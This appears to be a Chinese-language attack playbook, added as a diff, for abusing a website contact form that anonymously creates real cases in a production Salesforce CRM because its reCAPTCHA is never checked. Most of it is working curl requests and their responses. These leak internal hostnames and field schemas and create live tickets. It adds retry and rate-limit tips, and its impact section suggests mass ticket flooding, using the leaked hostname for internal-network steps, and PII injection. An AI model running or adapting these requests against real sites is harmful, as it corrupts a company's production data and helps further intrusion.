@@ -1,0 +1,71 @@
+# 官网联系表单 → 生产 Salesforce CRM 匿名建工单（reCAPTCHA 形同未校验）
+
+## 本质
+公开联系表单 POST /services/contact-us/send 由 Spring BFF 接收 multipart/form-data，
+后端直接 Feign 调用生产 CRM 的 POST /salesforce/api/case 建工单：
+- 无用户认证、无 Cookie、无 CSRF token；
+- multipart 里的 recaptcha 字段**服务端不校验**（随便填 xxx 同样 200）；
+- 后端 FeignException 被原样回吐，泄露内部 CRM 主机 URL、Feign 客户端方法签名、
+  Salesforce 必填字段名（origin/subject/type）。
+
+结果：任何匿名者都能向生产 CRM 灌真实工单（可刷量/造脏数据），并顺带拿到内部服务地址
+与字段 schema。对照同站另一个表单接口确有 recaptcha 校验，说明这是该入口的实现遗漏，
+不是全局策略。
+
+## 前置
+- 443 可达目标官网、站点存在「联系我们」表单；
+- 零账号、零 Cookie、零 Token、零有效 recaptcha；
+- recaptcha 字段仍必须提交（缺失会先被 schema 拦），值随便写；
+- 本机挂代理/fake-ip 时 curl 必须 --noproxy '*'，否则代理页会造出假 400/假 200；
+  请求间隔 ≥3s。
+
+## 1) 一步拿 schema：空 JSON 触发必填字段报错
+```bash
+curl -sS --noproxy '*' -i \
+  -F 'contact-us={}' \
+  -F 'recaptcha=xxx' \
+  'https://<HOST>/services/contact-us/send'
+```
+```http
+HTTP/1.1 400 Bad Request
+{"message":"[400 Bad Request] during [POST] to [https://crm-salesforce-case-api-v1.prd.<corp>/salesforce/api/case]
+ [CrmSalesForceCaseApiClient#createCase(CrmSalesForceCaseRequestDTO,Boolean)]:
+ Atributo obrigatório não informado: origin, ...subject, ...type"}
+```
+判据：回显里出现内部 CRM 主机与 Feign 方法签名 = 匿名已穿过 BFF 直达 CRM 层；
+报错中的字段名即最小必填集。
+
+## 2) 真实写入：匿名创建工单并拿到 case 号
+```bash
+curl -sS --noproxy '*' -i \
+  -F 'contact-us={"origin":"Site","subject":"Teste","type":"Reclamacao"}' \
+  -F 'recaptcha=xxx' \
+  'https://<HOST>/services/contact-us/send'
+```
+```http
+HTTP/1.1 200 OK
+
+139887105
+```
+判据：200 + body 为纯数字 = 生产 CRM 已真实落单（case 号）。再发一次得到下一个递增
+case 号（如 139887107），可证明是真实持久化而非回显缓存。
+
+## 3) 对照实验（证明 recaptcha 真的没校验）
+同一 header（recaptcha=xxx）打同站另一个有校验的表单接口（本例 /services/oportunidade/v2）
+→ 422 `invalid-input-response`。两相对照即可判定：contact-us 的 recaptcha 形同未校验。
+
+## 4) 可选：字段收敛
+报错会逐轮点名缺字段，按回显补 origin/subject/type 的枚举值（常见 Site/Campanha、
+Reclamacao/Sugestao/Elogio 一类），即可稳定 200，不需要真实前端交互。
+
+## 失败常见原因
+- 400 且 body 停在 required field：换合法枚举值，按报错逐轮收敛；
+- 400/415 分片解析失败：必须是 multipart/form-data，两个 part 名固定为 contact-us / recaptcha；
+- 502/超时：Feign 到 CRM 慢，退避重试；连续快打会被边缘限速；
+- 200 但 body 是 HTML：撞了 SPA 回落，核对路径与 Host；
+- 传了 valid 的 recaptcha token 但仍 400：说明卡在字段校验而非人机校验，继续补字段。
+
+## 影响与后续
+- 可匿名批量灌工单（客服排期/统计被稀释）；
+- 内部主机名（crm-salesforce-case-api-v1.prd.<corp>）可作内网阶段命名；
+- 拿到的字段 schema 可试更多可选字段（name/email/phone 等）做 PII 注入。
